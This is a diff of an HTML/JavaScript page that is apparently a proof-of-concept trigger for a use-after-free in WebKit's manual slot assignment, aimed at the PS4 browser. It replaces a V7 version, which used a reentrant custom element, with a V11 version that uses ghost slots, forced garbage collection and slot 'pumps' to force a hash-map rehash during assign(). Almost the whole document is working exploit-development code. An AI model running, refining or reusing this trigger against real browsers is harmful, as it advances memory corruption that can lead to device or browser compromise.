@@ -1,286 +1,196 @@
 <!DOCTYPE html>
-<html>
-<head>
 <meta charset="utf-8">
-<title>PS4 ManualSlotAssignment UAF V7</title>
+<title>ManualSlotAssignment UAF — Realistic V11</title>
 <style>
-body { font-family: Arial; margin: 12px; }
-button { padding: 10px; }
-pre {
-    white-space: pre-wrap;
-    overflow-wrap: anywhere;
-    font-size: 13px;
-}
-.case {
-    display: block;
-    position: relative;
-    width: 300px;
-    height: 35px;
-    margin: 2px;
-}
+  body   { font: 13px monospace; margin: 12px; }
+  pre    { white-space: pre-wrap; }
+  #stage { position: absolute; left: -9999px; }
 </style>
-</head>
 <body>
-
-<h3>ManualSlotAssignment UAF V7 (Corrigido)</h3>
-<button onclick="runTest()">RUN ALL 27 TESTS</button>
-<pre id="out">Ready.</pre>
+<button id="run">RUN V11 (15 cases)</button>
+<pre id="log">Ready.</pre>
 <div id="stage"></div>
 
 <script>
-var out = document.getElementById("out");
-var stage = document.getElementById("stage");
-var running = false;
+const $log = document.getElementById('log');
+function log(s) { $log.textContent += s + '\n'; }
 
-function log(s) {
-    out.textContent += s + "\n";
+/* ---------- GC ---------- */
+function jsGc() {
+  function rec(n, seed) {
+    if (n < 1) return {};
+    var t = { i: 'ab' + seed + (seed / 100000) };
+    t += 'foo';
+    return rec(n - 1, seed);
+  }
+  for (var i = 0; i < 10000; i++) rec(10, i);
 }
-
-function gc() {
-    function gcRec(n) {
-        if (n < 1) return {};
-        var temp = { i: "ab" + i + (i / 100000) };
-        temp += "foo";
-        gcRec(n - 1);
-    }
-    for (var i = 0; i < 10000; i++) gcRec(10);
-}
-
-function sleep(ms) {
-    return new Promise(function(r) {
-        setTimeout(r, ms);
-    });
-}
-
+function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
 function pressure() {
-    var a = [];
-    for (var i = 0; i < 10000; i++) a.push({ n: i });
-    for (var j = 0; j < 100; j++) a.push(new Float64Array(1024));
+  const a = [];
+  for (let i = 0; i < 10000; i++) a.push({ n: i });
+  for (let j = 0; j < 100; j++) a.push(new Float64Array(1024));
 }
+async function fullgc(delay = 150) { jsGc(); pressure(); await sleep(delay); }
 
-/* Reentrancy hook:
- * Fires from EvilElement's connectedCallback/disconnectedCallback,
- * which run synchronously during slotManualAssignmentDidChange.
- * Mutating m_slots from here is what triggers cleanup/rehash
- * while the outer function still holds a raw reference to a Vector
- * stored inside the WeakHashMap. */
-var activeHook = null;
-var hookFired = 0;
+/* ---------- Estado ---------- */
+const ghostRefs = [];   // WeakRef apenas dos ghosts da Variante A
 
-class EvilElement extends HTMLElement {
-    connectedCallback() {
-        if (activeHook) { hookFired++; activeHook("connected"); }
+function makeCase(ghosts, pumps, idx, keepAlive) {
+  const host = document.createElement('div');
+  document.getElementById('stage').appendChild(host);
+
+  const shadowRoot = host.attachShadow({
+    mode: 'open',
+    slotAssignment: 'manual'
+  });
+
+  const targetSlot = shadowRoot.appendChild(document.createElement('slot'));
+  const otherSlot  = shadowRoot.appendChild(document.createElement('slot'));
+  const childA     = host.appendChild(document.createElement('span'));
+  const childB     = host.appendChild(document.createElement('span'));
+  targetSlot.assign(childA);
+  otherSlot.assign(childB);
+
+  /* Variante B mantém os ghosts vivos até o trigger.
+     Variante A remove imediatamente e NÃO retém referência forte. */
+  const ghostList = keepAlive ? [] : null;
+
+  for (let i = 0; i < ghosts; i++) {
+    const g = document.createElement('slot');
+    shadowRoot.appendChild(g);
+
+    if (keepAlive) {
+      ghostList.push(g);
+    } else {
+      ghostRefs.push(new WeakRef(g));
+      g.remove();
     }
-    disconnectedCallback() {
-        if (activeHook) { hookFired++; activeHook("disconnected"); }
-    }
-}
+  }
 
-if (typeof customElements !== "undefined" &&
-    !customElements.get("evil-el")) {
-    customElements.define("evil-el", EvilElement);
-}
-
-function createCase(ghosts, pumps, index) {
-    var host = document.createElement("div");
-    host.className = "case";
-    host.style.cssText =
-        "display:block;position:relative;width:300px;height:35px;";
-    stage.appendChild(host);
-
-    var root = host.attachShadow({
-        mode: "open",
-        slotAssignment: "manual"
-    });
-
-    /* targetSlot: será reatribuído no trigger */
-    var targetSlot = root.appendChild(document.createElement("slot"));
-
-    /* otherSlot: NÃO atribuído no setup - usado dentro do hook
-     * para forçar mutações extras no mapa (reentrancy aninhada). */
-    var otherSlot = root.appendChild(document.createElement("slot"));
-
-    /* ghost slots: criados e removidos para avançar contador de
-     * operações do WeakHashMap e permitir verificação via WeakRef. */
-    var refs = [];
-    var ghostList = [];
-    for (var i = 0; i < ghosts; i++) {
-        var ghost = root.appendChild(document.createElement("slot"));
-        refs.push(new WeakRef(ghost));
-        ghostList.push(ghost);
-    }
-
-    /* baseline */
-    var childA = host.appendChild(document.createElement("span"));
-    childA.textContent = "A-" + index;
-    targetSlot.assign(childA);
-
-    /* remover ghosts DEPOIS do baseline */
-    for (var j = 0; j < ghostList.length; j++) {
-        ghostList[j].remove();
-    }
-    ghostList = null;
-
-    return {
-        index: index,
-        host: host,
-        root: root,
-        targetSlot: targetSlot,
-        otherSlot: otherSlot,
-        childA: childA,
-        ghosts: ghosts,
-        pumps: pumps,
-        refs: refs
-    };
+  return {
+    idx, ghosts, pumps, keepAlive,
+    host, shadowRoot, targetSlot, otherSlot,
+    childA, childB, ghostList
+  };
 }
 
 function countDead(refs) {
-    var dead = 0;
-    for (var i = 0; i < refs.length; i++) {
-        if (!refs[i].deref()) dead++;
-    }
-    return dead;
+  let d = 0;
+  for (const r of refs) if (!r.deref()) d++;
+  return d;
 }
 
-function triggerCase(testCase) {
-    var target = testCase.targetSlot;
-    var other = testCase.otherSlot;
-    var host = testCase.host;
-    var root = testCase.root;
-    var reentered = false;
+function trigger(c) {
+  /* Variante B: remover os ghosts vivos agora avança o contador
+     de operações no instante do trigger. */
+  if (c.keepAlive && c.ghostList) {
+    for (const g of c.ghostList) g.remove();
+    c.ghostList.length = 0;
+  }
 
-    hookFired = 0;
+  /* Pumps: pares reais add+remove (cada par = 2 ops em m_slots). */
+  for (let i = 0; i < c.pumps; i++) {
+    const s = c.shadowRoot.appendChild(document.createElement('slot'));
+    s.remove();
+  }
 
-    activeHook = function(reason) {
-        if (reentered) return;
-        reentered = true;
+  /* Trigger assign() */
+  const repl = document.createElement('span');
+  repl.textContent = 'r-' + c.idx;
+  c.host.appendChild(repl);
 
-        /* Mutação agressiva de m_slots: cada appendChild é um set() no
-         * WeakHashMap, avançando o contador de operações. Ao ultrapassar
-         * o threshold, ocorre cleanup + rehash - liberando o Vector
-         * que slotManualAssignmentDidChange ainda referencia. */
-        var added = [];
-        for (var k = 0; k < testCase.pumps; k++) {
-            added.push(root.appendChild(document.createElement("slot")));
-        }
+  const t0 = performance.now();
+  c.targetSlot.assign(repl);
+  const dt = performance.now() - t0;
 
-        /* Reentrância aninhada: atribuir otherSlot dispara outro
-         * slotManualAssignmentDidChange dentro do atual. */
-        var dummy = host.appendChild(document.createElement("span"));
-        dummy.textContent = "dummy-" + testCase.index + "-" + reason;
-        try { other.assign(dummy); } catch (e) {}
+  /* Verificação pós-trigger */
+  const after = c.targetSlot.assignedNodes();
+  const ok = after.length === 1 && after[0] === repl;
 
-        /* Remoções para forçar mais operações de mapa. */
-        for (var m = 0; m < added.length; m += 2) {
-            added[m].remove();
-        }
-    };
+  c.host.remove();
+  return { dt, ok, len: after.length };
+}
 
+async function run() {
+  $log.textContent = '';
+  ghostRefs.length = 0;
+  document.getElementById('stage').innerHTML = '';
+
+  if (!HTMLSlotElement.prototype.assign ||
+      !Element.prototype.attachShadow ||
+      typeof WeakRef !== 'function') {
+    log('ABORT: APIs ausentes');
+    return;
+  }
+
+  const cases = [];
+  let idx = 0;
+
+  /* Variante A: ghosts removidos no setup */
+  for (const ghosts of [20, 40, 60]) {
+    for (const mult of [1, 2, 3]) {
+      cases.push(makeCase(ghosts, ghosts * mult, idx++, false));
+    }
+  }
+
+  /* Variante B: ghosts vivos até o trigger */
+  for (const ghosts of [40, 60]) {
+    for (const mult of [1, 2, 3]) {
+      cases.push(makeCase(ghosts, ghosts * mult, idx++, true));
+    }
+  }
+
+  log(`[setup] cases=${cases.length} ghostRefs=${ghostRefs.length}`);
+  document.body.offsetHeight;
+  log('[layout] forced');
+
+  /* GC — apenas Variante A é coletável */
+  log('[gc]');
+  let rounds = 0, allDead = false;
+  while (rounds < 30) {
+    rounds++;
+    await fullgc(120);
+    const dead = countDead(ghostRefs);
+    log(`  round ${rounds}: dead=${dead}/${ghostRefs.length}`);
+    if (dead === ghostRefs.length) { allDead = true; break; }
+  }
+  log(`[gc] allDead=${allDead} (variant A only)`);
+
+  if (!allDead) {
+    log('[WARN] Variante A não foi 100% coletada — estado do m_slots ' +
+        'pode não ser o ideal para o trigger.');
+  }
+
+  /* Trigger */
+  log('[trigger]');
+  let corrupt = 0, thrown = 0;
+
+  for (const c of cases) {
     try {
-        /* evil entra na flat tree -> connectedCallback -> hook. */
-        var evil = document.createElement("evil-el");
-        evil.textContent = "evil-" + testCase.index;
-        target.assign(evil);
-
-        /* evil sai da flat tree -> disconnectedCallback -> hook. */
-        var replacement = document.createElement("span");
-        replacement.textContent = "replacement-" + testCase.index;
-        target.assign(replacement);
+      const r = trigger(c);
+      log(`  CASE ${c.idx} ghosts=${c.ghosts} pumps=${c.pumps} ` +
+          `keepAlive=${c.keepAlive} dt=${r.dt.toFixed(2)}ms ` +
+          `ok=${r.ok} len=${r.len}`);
+      if (!r.ok) corrupt++;
     } catch (e) {
-        /* silencioso: crash/exception esperado em build vulnerável */
-    } finally {
-        activeHook = null;
+      thrown++;
+      log(`  THROW case=${c.idx}: ${e}`);
     }
+  }
 
-    host.remove();
+  log(`[trigger] corrupt=${corrupt} thrown=${thrown}`);
+
+  if (corrupt || thrown) {
+    log('[RESULT] ANOMALY — UAF com efeito JS-visível');
+  } else {
+    log('[RESULT] Sem anomalia JS-visível. Em release PS4 sem ASan, ' +
+        'isso é esperado mesmo com a vulnerabilidade. Confirmar nativamente.');
+  }
+  log('=== DONE ===');
 }
 
-async function runTest() {
-    if (running) return;
-    running = true;
-    out.textContent = "";
-    stage.innerHTML = "";
-
-    if (typeof WeakRef !== "function" ||
-        !Element.prototype.attachShadow ||
-        !HTMLSlotElement.prototype.assign) {
-        log("Required APIs unavailable.");
-        running = false;
-        return;
-    }
-
-    if (typeof customElements === "undefined") {
-        log("WARNING: customElements unavailable - reentrancy disabled.");
-    }
-
-    var cases = [];
-    var index = 0;
-    var totalGhosts = 0;
-
-    log("Building 27 independent cases...");
-
-    try {
-        for (var ghosts = 20; ghosts <= 100; ghosts += 10) {
-            for (var multiplier = 1; multiplier <= 3; multiplier++) {
-                var pumps = ghosts * multiplier;
-                var item = createCase(ghosts, pumps, index++);
-                cases.push(item);
-                totalGhosts += ghosts;
-            }
-        }
-    } catch (e) {
-        log("Setup exception: " + e);
-        running = false;
-        return;
-    }
-
-    log("Cases: " + cases.length);
-    log("Total ghost slots: " + totalGhosts);
-    log("Forcing layout...");
-    document.body.offsetHeight;
-
-    log("Waiting for collection...");
-    var round = 0;
-    var allCollected = false;
-
-    while (round < 30) {
-        round++;
-        gc();
-        pressure();
-        await sleep(500);
-        var deadTotal = 0;
-        for (var i = 0; i < cases.length; i++)
-            deadTotal += countDead(cases[i].refs);
-        log("GC round " + round + " | dead " + deadTotal + "/" + totalGhosts);
-        if (deadTotal === totalGhosts) {
-            allCollected = true;
-            break;
-        }
-    }
-
-    log("Collection confirmed: " + allCollected);
-    await sleep(0);
-
-    log("Starting trigger sweep...");
-    log("Each case triggers reentrancy via EvilElement callback.");
-
-    for (var j = 0; j < cases.length; j++) {
-        var item = cases[j];
-        log("CASE " + item.index +
-            " | ghosts=" + item.ghosts +
-            " | pumps=" + item.pumps);
-        try {
-            triggerCase(item);
-            log("Assignment returned. hookFired=" + hookFired);
-        } catch (e) {
-            log("Exception: " + e + " | hookFired=" + hookFired);
-        }
-    }
-
-    log("ALL 27 TRIGGERS EXECUTED.");
-    running = false;
-}
+document.getElementById('run').onclick = () =>
+  run().catch(e => log('FATAL: ' + (e && e.stack || e)));
 </script>
-
 </body>
-</html>
